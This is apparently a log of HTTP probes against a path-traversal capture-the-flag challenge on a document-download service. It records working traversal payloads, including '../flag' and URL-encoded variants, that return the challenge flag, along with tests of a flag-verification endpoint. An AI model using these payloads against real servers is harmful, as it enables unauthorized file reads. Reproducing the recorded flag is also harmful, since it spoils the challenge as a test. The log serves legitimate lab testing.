@@ -1,0 +1,247 @@
+﻿===== HTTP probes: cns-path-traversal (HOST_PORT=18009) =====
+### timestamp
+2026-12-29 21:45:19 +08:00
+
+### GET /healthz (headers + body)
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:19 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 45
+Connection: keep-alive
+ETag: W/"2d-jIQ41KM4PeYBeuSH1xU44nKzWD4"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"status":"UP","app":"UP","service":"dochub"}
+
+### GET / (headers only)
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:20 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 14033
+Connection: keep-alive
+ETag: W/"36d1-RiCx+RsPcSnLBos6EfJ2iFcLP+c"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+
+### GET /static/style.css (headers only)
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:20 GMT
+Content-Type: text/css; charset=UTF-8
+Content-Length: 17734
+Connection: keep-alive
+Accept-Ranges: bytes
+Cache-Control: public, max-age=3600
+Last-Modified: Tue, 29 Dec 2026 13:40:22 GMT
+ETag: W/"4546-1a2c207d170"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+
+### GET /download?file=product-manual.md (headers + first body lines)
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:21 GMT
+Content-Type: text/markdown; charset=utf-8
+Content-Length: 3999
+Connection: keep-alive
+Content-Disposition: attachment; filename="product-manual.md"
+Cache-Control: private, no-store
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+# DocHub 产品手册 v2.4
+
+> 更新日期：2026-12-18 · 适用版本：DocHub 2.4.x · 文档编号：DH-PM-024
+
+## 1. 产品简介
+
+### GET /download?file=training-guide.txt (headers + first body lines)
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:22 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 3861
+Connection: keep-alive
+Content-Disposition: attachment; filename="training-guide.txt"
+Cache-Control: private, no-store
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+DocHub 新成员培训资料
+版本：2026.12 | 更新日期：2026-11-30 | 文档编号：DH-TR-2026-12
+=====================================================================
+
+一、培训目标
+
+### GET /download?file=missing-report.txt (status only)
+HTTP 404 bytes=2211 content_type=text/html; charset=utf-8
+
+### GET /download (missing param, status only)
+HTTP 400 bytes=2196 content_type=text/html; charset=utf-8
+
+### GET /download?file= (empty param, status only)
+HTTP 400 bytes=2196 content_type=text/html; charset=utf-8
+
+### GET /download?file[]=product-manual.md (array param, status only)
+HTTP 400 bytes=2196 content_type=text/html; charset=utf-8
+
+### direct flag and static paths (status only)
+/flag -> HTTP 404
+/flag.txt -> HTTP 404
+/app/flag -> HTTP 404
+/static/flag -> HTTP 404
+/static/flag.txt -> HTTP 404
+/docs/flag -> HTTP 404
+/docs/product-manual.md -> HTTP 404
+/static/docs/product-manual.md -> HTTP 404
+
+### GET /download?file=../flag (headers + body)
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:24 GMT
+Content-Type: application/octet-stream
+Content-Length: 42
+Connection: keep-alive
+Content-Disposition: attachment; filename="flag"
+Cache-Control: private, no-store
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+flag{dev_path_traversal_node_express_2026}
+
+### GET /download?file=..%2Fflag (body only)
+flag{dev_path_traversal_node_express_2026}
+
+
+### GET /download?file=%2e%2e%2fflag (body only)
+flag{dev_path_traversal_node_express_2026}
+
+
+### GET /download?file=/app/flag (body only)
+flag{dev_path_traversal_node_express_2026}
+
+
+### GET /download?file=%252e%252e%252fflag (double-encoded, status only)
+HTTP 404 bytes=2211
+
+### POST /verify correct flag (body sent from temp JSON file to avoid shell quote stripping)
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:26 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 15
+Connection: keep-alive
+ETag: W/"f-RXldO3kjYZT44fzZcfOGl5Df5wc"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"passed":true}
+
+### POST /verify wrong flag
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:28 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 16
+Connection: keep-alive
+ETag: W/"10-plkFcpcVrQOogw8E9HbNaXoPV34"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"passed":false}
+
+### POST /verify missing flag
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:29 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 16
+Connection: keep-alive
+ETag: W/"10-plkFcpcVrQOogw8E9HbNaXoPV34"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"passed":false}
+
+### POST /verify empty flag
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:31 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 16
+Connection: keep-alive
+ETag: W/"10-plkFcpcVrQOogw8E9HbNaXoPV34"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"passed":false}
+
+### POST /verify non-string flag
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:32 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 16
+Connection: keep-alive
+ETag: W/"10-plkFcpcVrQOogw8E9HbNaXoPV34"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"passed":false}
+
+### POST /verify malformed JSON
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:34 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 16
+Connection: keep-alive
+ETag: W/"10-plkFcpcVrQOogw8E9HbNaXoPV34"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"passed":false}
+
+### POST /verify non-JSON body
+HTTP/1.1 200 OK
+Server: nginx
+Date: Tue, 29 Dec 2026 13:45:36 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 16
+Connection: keep-alive
+ETag: W/"10-plkFcpcVrQOogw8E9HbNaXoPV34"
+Content-Security-Policy: default-src 'self'; script-src 'none'; style-src 'self'; img-src 'self' data:; font-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; form-action 'self'
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+
+{"passed":false}
